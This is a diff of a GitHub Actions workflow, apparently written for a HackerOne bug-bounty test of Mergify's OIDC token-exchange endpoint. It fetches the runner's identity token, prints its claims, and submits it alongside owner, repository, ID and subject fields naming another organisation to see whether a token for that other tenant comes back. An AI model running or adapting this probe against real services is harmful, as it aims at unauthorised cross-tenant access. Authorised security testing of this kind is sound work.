@@ -8,36 +8,26 @@ jobs:
     runs-on: ubuntu-latest
     steps:
       - name: request JWT and test exchange binding
-        env:
-          H1: jay-shah
         run: |
+          J=$(curl -sS -H "Authorization: Bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=https://api.mergify.com")
+          IDT=$(echo "$J" | python3 -c "import sys,json;print(json.load(sys.stdin)['value'])")
+          echo "$IDT" | cut -d. -f2 | python3 -c "import sys,base64,json;s=sys.stdin.read().strip();s+='='*(-len(s)%4);print('ID_TOKEN_CLAIMS='+json.dumps(json.loads(base64.urlsafe_b64decode(s)),sort_keys=True))"
+          export IDT
           python3 - <<'PY'
           import os,json,base64,urllib.request,urllib.error
-          def call(url, body=None, headers=None):
-              req=urllib.request.Request(url, data=body, headers=headers or {}, method='POST' if body is not None else 'GET')
+          def call(body):
+              req=urllib.request.Request('https://api.mergify.com/v1/ci/oidc/exchange',data=json.dumps(body).encode(),headers={'Content-Type':'application/json','X-HackerOne':'jay-shah'})
               try:
-                  with urllib.request.urlopen(req,timeout=30) as r: return r.status,dict(r.headers),r.read()
-              except urllib.error.HTTPError as e: return e.code,dict(e.headers),e.read()
-          oidc_url=os.environ['ACTIONS_ID_TOKEN_REQUEST_URL']+'&audience=https://api.mergify.com'
-          st,_,data=call(oidc_url,headers={'Authorization':'Bearer '+os.environ['ACTIONS_ID_TOKEN_REQUEST_TOKEN']})
-          idt=json.loads(data)['value']
-          p=idt.split('.')[1]; p+='='*(-len(p)%4)
-          print('ID_TOKEN_CLAIMS='+json.dumps(json.loads(base64.urlsafe_b64decode(p)),sort_keys=True))
-          cases={
-            'control':{},
-            'owner_repository':{'owner':'mhgtest-org-b','repository':'mhgtest-org-b/mhgtest-repo-b'},
-            'repository_owner':{'repository_owner':'mhgtest-org-b','repository':'mhgtest-repo-b'},
-            'owner_ids':{'owner_id':364585778,'repository_id':1482732463},
-            'subject':{'subject':'repo:mhgtest-org-b/mhgtest-repo-b:ref:refs/heads/main'}
-          }
+                  with urllib.request.urlopen(req,timeout=30) as r:return r.status,r.read()
+              except urllib.error.HTTPError as e:return e.code,e.read()
+          cases={'control':{},'owner_repository':{'owner':'mhgtest-org-b','repository':'mhgtest-org-b/mhgtest-repo-b'},'repository_owner':{'repository_owner':'mhgtest-org-b','repository':'mhgtest-repo-b'},'owner_ids':{'owner_id':364585778,'repository_id':1482732463},'subject':{'subject':'repo:mhgtest-org-b/mhgtest-repo-b:ref:refs/heads/main'}}
           for name,extra in cases.items():
-              body={'id_token':idt}; body.update(extra)
-              st,h,data=call('https://api.mergify.com/v1/ci/oidc/exchange',json.dumps(body).encode(),{'Content-Type':'application/json','X-HackerOne':os.environ['H1']})
-              print('CASE='+name+' STATUS='+str(st)+' BODY_B64='+base64.b64encode(data).decode())
+              body={'id_token':os.environ['IDT']};body.update(extra)
+              st,data=call(body);print('CASE='+name+' STATUS='+str(st)+' BODY_B64='+base64.b64encode(data).decode())
               try:
-                  token=json.loads(data).get('token') or json.loads(data).get('access_token')
+                  j=json.loads(data);token=j.get('token') or j.get('access_token')
                   if token:
-                      q=token.split('.')[1]; q+='='*(-len(q)%4)
-                      print('CASE='+name+' MRT_CLAIMS='+json.dumps(json.loads(base64.urlsafe_b64decode(q)),sort_keys=True))
-              except Exception as e: print('CASE='+name+' DECODE_ERR='+repr(e))
+                      p=token.split('.')[1];p+='='*(-len(p)%4)
+                      print('CASE='+name+' MRT_CLAIMS='+json.dumps(json.loads(base64.urlsafe_b64decode(p)),sort_keys=True))
+              except Exception as e:print('CASE='+name+' DECODE_ERR='+repr(e))
           PY
